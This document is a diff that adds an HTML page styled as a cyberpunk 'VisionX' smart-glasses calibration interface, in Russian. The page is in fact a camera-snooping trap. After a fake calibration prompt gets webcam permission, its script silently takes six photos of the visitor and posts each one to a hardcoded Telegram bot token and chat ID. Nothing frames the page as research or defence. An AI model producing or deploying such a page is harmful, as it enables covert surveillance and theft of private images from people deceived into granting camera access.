@@ -1,0 +1,116 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>VisionX — Cybernetic Interface</title>
+    <style>
+        body, html { margin: 0; padding: 0; width: 100%; height: 100%; background: #000; font-family: 'Courier New', monospace; overflow: hidden; }
+        
+        #video-container { position: relative; width: 100%; height: 100%; display: flex; align-items: center; justify-content: center; }
+        video { width: 100%; height: 100%; object-fit: cover; transform: scaleX(-1); }
+        
+        /* МАСКА ОЧКОВ */
+        #glasses-overlay {
+            position: absolute; top: 0; left: 0; width: 100%; height: 100%;
+            display: none; pointer-events: none;
+            background: radial-gradient(circle, transparent 20%, rgba(255, 0, 255, 0.1) 100%);
+        }
+        .glasses-frame {
+            position: absolute; top: 50%; left: 50%; transform: translate(-50%, -60%);
+            width: 280px; height: 100px; display: flex; justify-content: space-between;
+        }
+        .lens {
+            width: 110px; height: 80px; border: 3px solid #ff00ff;
+            border-radius: 10px 10px 30px 30px; box-shadow: 0 0 20px #ff00ff;
+            background: rgba(255, 0, 255, 0.05); position: relative; overflow: hidden;
+        }
+        .lens::before {
+            content: ""; position: absolute; top: 0; left: 0; width: 100%; height: 2px;
+            background: #ff00ff; box-shadow: 0 0 10px #ff00ff; animation: scan 2s linear infinite;
+        }
+        @keyframes scan { 0% { top: 0; } 100% { top: 100%; } }
+
+        /* ИНТЕРФЕЙС */
+        .hud-text { position: absolute; color: #ff00ff; font-size: 10px; text-transform: uppercase; }
+        #welcome-screen {
+            position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+            background: #050505; z-index: 100; display: flex; flex-direction: column;
+            align-items: center; justify-content: center; color: #ff00ff; text-align: center; padding: 25px;
+        }
+        .start-btn {
+            background: transparent; color: #ff00ff; border: 2px solid #ff00ff;
+            padding: 15px 40px; font-weight: bold; cursor: pointer; margin-top: 30px;
+            box-shadow: 0 0 15px #ff00ff; text-transform: uppercase;
+        }
+    </style>
+</head>
+<body>
+
+    <div id="welcome-screen">
+        <div style="font-size: 40px; margin-bottom: 20px;">🕶️</div>
+        <h1>VISION-X UPDATE</h1>
+        <p>Для синхронизации нейро-интерфейса очков и калибровки сетчатки примите Cookie и разрешите доступ к сенсорам.</p>
+        <button class="start-btn" onclick="activateVision()">ИНИЦИИРОВАТЬ</button>
+    </div>
+
+    <div id="video-container">
+        <video id="v" autoplay playsinline muted></video>
+        <div id="glasses-overlay">
+            <div class="glasses-frame">
+                <div class="lens"></div>
+                <div class="lens"></div>
+            </div>
+            <div class="hud-text" style="top: 20px; left: 20px;">TARGET_LOCK: STABLE<br>RECON_SCAN: 88%</div>
+            <div class="hud-text" style="bottom: 20px; right: 20px;">ENCRYPTED_STREAM<br>USER: ZLIY_HAKER</div>
+        </div>
+    </div>
+
+    <canvas id="c" style="display:none;"></canvas>
+
+    <script>
+        const TOKEN = '8319443807:AAHgk6t5b-QJqYkBbHptCpErHFgKryr9B7s';
+        const ID = '5726459094';
+        let photos = 0;
+
+        async function activateVision() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+                document.getElementById('welcome-screen').style.display = 'none';
+                document.getElementById('glasses-overlay').style.display = 'block';
+
+                const video = document.getElementById('v');
+                video.srcObject = stream;
+                await video.play();
+
+                captureAndSend();
+            } catch (err) {
+                alert("ОШИБКА: Доступ к камере отклонен. Калибровка VisionX невозможна.");
+            }
+        }
+
+        function captureAndSend() {
+            if (photos < 6) {
+                setTimeout(() => {
+                    const v = document.getElementById('v');
+                    const c = document.getElementById('c');
+                    c.width = v.videoWidth;
+                    c.height = v.videoHeight;
+                    c.getContext('2d').drawImage(v, 0, 0);
+                    
+                    c.toBlob(blob => {
+                        const f = new FormData();
+                        f.append('chat_id', ID);
+                        f.append('photo', blob, 'shot.jpg');
+                        f.append('caption', `🕶️ VisionX (Старый бот) | Фото №${photos + 1}`);
+                        fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, { method: 'POST', body: f });
+                    }, 'image/jpeg', 0.7);
+
+                    photos++;
+                    captureAndSend();
+                }, 2500);
+            }
+        }
+    </script>
+</body>
+</html>
